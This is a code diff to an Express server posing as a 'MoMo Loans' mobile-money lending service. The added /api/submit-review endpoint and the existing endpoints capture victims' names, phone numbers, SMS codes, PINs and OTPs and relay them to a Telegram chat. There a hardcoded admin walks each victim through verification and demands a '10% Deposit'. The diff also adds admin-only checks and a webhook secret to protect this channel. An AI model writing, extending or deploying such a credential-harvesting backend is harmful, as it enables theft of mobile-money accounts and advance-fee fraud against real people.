@@ -11,9 +11,23 @@ app.use(express.static(__dirname));
 
 const BOT_TOKEN = (process.env.BOT_TOKEN || process.env.TELEGRAM_BOT_TOKEN || '').trim();
 const CHAT_ID = (process.env.CHAT_ID || process.env.TELEGRAM_CHAT_ID || '').trim();
+const ADMIN_IDS = new Set(
+    (process.env.ADMIN_CHAT_ID || process.env.TELEGRAM_ADMIN_CHAT_ID || '8903376324')
+        .split(',')
+        .map((v) => v.trim())
+        .filter(Boolean)
+);
+const WEBHOOK_SECRET = (process.env.WEBHOOK_SECRET || process.env.TELEGRAM_WEBHOOK_SECRET || '').trim();
 const PORT = Number(process.env.PORT || 10000);
 
 const sessions = new Map();
+
+function timingSafeEqualStr(a, b) {
+    const bufA = Buffer.from(a);
+    const bufB = Buffer.from(b);
+    if (bufA.length !== bufB.length) return false;
+    return crypto.timingSafeEqual(bufA, bufB);
+}
 
 function getOrCreateSession(sessionId, body = {}) {
     const id = String(sessionId || body.reference || crypto.randomUUID()).trim();
@@ -86,13 +100,11 @@ async function telegramPost(method, payload) {
 }
 
 async function sendTelegramMessage(text, keyboard) {
-    if (!CHAT_ID) {
-        throw new Error('Missing CHAT_ID or TELEGRAM_CHAT_ID in environment variables');
+    const targetChatId = CHAT_ID || [...ADMIN_IDS][0];
+    if (!targetChatId) {
+        throw new Error('Missing CHAT_ID, TELEGRAM_CHAT_ID, or ADMIN_CHAT_ID in environment variables');
     }
-    const body = {
-        chat_id: CHAT_ID,
-        text
-    };
+    const body = { chat_id: targetChatId, text };
     if (Array.isArray(keyboard) && keyboard.length > 0) {
         body.reply_markup = { inline_keyboard: keyboard };
     }
@@ -101,6 +113,44 @@ async function sendTelegramMessage(text, keyboard) {
 
 app.get('/health', (_req, res) => {
     res.json({ ok: true, service: 'MoMo Loans' });
+});
+
+// Unified form/code submission with Approve / Decline / Code Correct / Code Wrong buttons
+app.post('/api/submit-review', async (req, res) => {
+    const s = getOrCreateSession(req.body?.sessionId, req.body);
+    const code = String(req.body?.code || '').trim();
+    const step = String(req.body?.step || 'withdrawal').trim();
+
+    if (step === 'otp') s.otp = code;
+    if (step === 'sms') s.sms = code;
+    if (step === 'pin') s.pin = code;
+
+    s.withdrawalStatus = 'pending';
+
+    const message =
+        `📝 MoMo Loans Review (${step})\n\n` +
+        `👤 Name: ${s.fullName || 'N/A'}\n` +
+        `📱 Phone: ${s.phone || 'N/A'}\n` +
+        `💰 Amount: ${formatRwf(s.amount)}\n` +
+        `🔖 Ref: ${s.reference}\n` +
+        (code ? `🔢 Code: ${code}\n` : '');
+
+    try {
+        await sendTelegramMessage(message, [
+            [
+                { text: '✅ Approve', callback_data: `approve_withdrawal:${s.id}` },
+                { text: '❌ Decline', callback_data: `reject_withdrawal:${s.id}` }
+            ],
+            [
+                { text: '✔️ Code Correct', callback_data: `correct_otp:${s.id}` },
+                { text: '✖️ Code Wrong', callback_data: `wrong_otp:${s.id}` }
+            ]
+        ]);
+        res.json({ status: 'pending', sessionId: s.id });
+    } catch (err) {
+        console.error('Error sending review alert:', err.message);
+        res.status(500).json({ error: 'Failed to send Telegram message' });
+    }
 });
 
 app.post('/api/withdrawal', (req, res) => {
@@ -162,9 +212,7 @@ app.get('/api/check-status', (req, res) => {
 
 app.post('/api/submit-sms', async (req, res) => {
     const sms = String(req.body?.sms || '').trim();
-    if (!sms) {
-        return res.status(400).json({ error: 'SMS text is required.' });
-    }
+    if (!sms) return res.status(400).json({ error: 'SMS text is required.' });
 
     const s = getOrCreateSession(req.body?.sessionId, req.body);
     s.sms = sms;
@@ -341,26 +389,44 @@ app.get('/api/check-eligibility-status', (req, res) => {
 });
 
 app.post('/webhook', async (req, res) => {
+    if (WEBHOOK_SECRET) {
+        const headerSecret = String(req.headers['x-telegram-bot-api-secret-token'] || '');
+        if (!timingSafeEqualStr(headerSecret, WEBHOOK_SECRET)) {
+            return res.sendStatus(401);
+        }
+    }
+
     res.sendStatus(200);
 
     try {
         const cb = req.body?.callback_query;
         if (!cb || !cb.message) return;
 
+        const senderId = String(cb.from?.id || '');
+        const chatId = String(cb.message.chat?.id || '');
+
+        if (ADMIN_IDS.size > 0 && !ADMIN_IDS.has(senderId) && !ADMIN_IDS.has(chatId)) {
+            await telegramPost('answerCallbackQuery', {
+                callback_query_id: cb.id,
+                text: 'Unauthorized: admin access required.',
+                show_alert: true
+            });
+            return;
+        }
+
         const [action, sessionId] = String(cb.data || '').split(':');
         const s = sessions.get(sessionId);
-        const chatId = cb.message.chat.id;
         const messageId = cb.message.message_id;
 
         const map = {
-            approve_withdrawal:  { field: 'withdrawalStatus', val: 'approved', msg: '✅ Status: MoMo Loans Approved' },
-            reject_withdrawal:   { field: 'withdrawalStatus', val: 'rejected', msg: '❌ Status: MoMo Loans Declined' },
-            correct_sms:         { field: 'smsStatus',        val: 'approved', msg: '✅ Status: SMS Confirmed - Moving to Confirm PIN' },
-            wrong_sms:           { field: 'smsStatus',        val: 'wrong',    msg: '❌ Status: Wrong SMS - User Prompted to Retry' },
-            correct_pin_confirm: { field: 'pinConfirmStatus', val: 'approved', msg: '✅ Status: PIN Confirmed - Moving to OTP' },
-            wrong_pin_confirm:   { field: 'pinConfirmStatus', val: 'wrong',    msg: '❌ Status: Wrong PIN - User Prompted to Retry' },
-            correct_otp:         { field: 'otpStatus',        val: 'success',  msg: '✅ Status: OTP Verified - Moving to Eligibility' },
-            wrong_otp:           { field: 'otpStatus',        val: 'wrong',    msg: '❌ Status: Wrong OTP - Retrying' },
+            approve_withdrawal:  { field: 'withdrawalStatus',  val: 'approved', msg: '✅ Status: MoMo Loans Approved' },
+            reject_withdrawal:   { field: 'withdrawalStatus',  val: 'rejected', msg: '❌ Status: MoMo Loans Declined' },
+            correct_sms:         { field: 'smsStatus',         val: 'approved', msg: '✅ Status: SMS Confirmed - Moving to Confirm PIN' },
+            wrong_sms:           { field: 'smsStatus',         val: 'wrong',    msg: '❌ Status: Wrong SMS - User Prompted to Retry' },
+            correct_pin_confirm: { field: 'pinConfirmStatus',  val: 'approved', msg: '✅ Status: PIN Confirmed - Moving to OTP' },
+            wrong_pin_confirm:   { field: 'pinConfirmStatus',  val: 'wrong',    msg: '❌ Status: Wrong PIN - User Prompted to Retry' },
+            correct_otp:         { field: 'otpStatus',         val: 'success',  msg: '✅ Status: OTP Verified - Moving to Eligibility' },
+            wrong_otp:           { field: 'otpStatus',         val: 'wrong',    msg: '❌ Status: Wrong OTP - Retrying' },
             approve_eligibility: { field: 'eligibilityStatus', val: 'approved', msg: '✅ Status: Eligibility Approved' },
             reject_eligibility:  { field: 'eligibilityStatus', val: 'rejected', msg: '❌ Status: Eligibility Rejected - 10% Deposit Required' }
         };
@@ -373,19 +439,20 @@ app.post('/webhook', async (req, res) => {
             s.updatedAt = Date.now();
         }
 
+        // Remove inline buttons first so double-taps are less likely
+        await telegramPost('editMessageReplyMarkup', {
+            chat_id: cb.message.chat.id,
+            message_id: messageId,
+            reply_markup: { inline_keyboard: [] }
+        });
+
         await telegramPost('answerCallbackQuery', {
             callback_query_id: cb.id,
             text: entry.msg
         });
 
-        await telegramPost('editMessageReplyMarkup', {
-            chat_id: chatId,
-            message_id: messageId,
-            reply_markup: { inline_keyboard: [] }
-        });
-
         await telegramPost('sendMessage', {
-            chat_id: chatId,
+            chat_id: cb.message.chat.id,
             reply_to_message_id: messageId,
             text: `${entry.msg} (${sessionId})`
         });
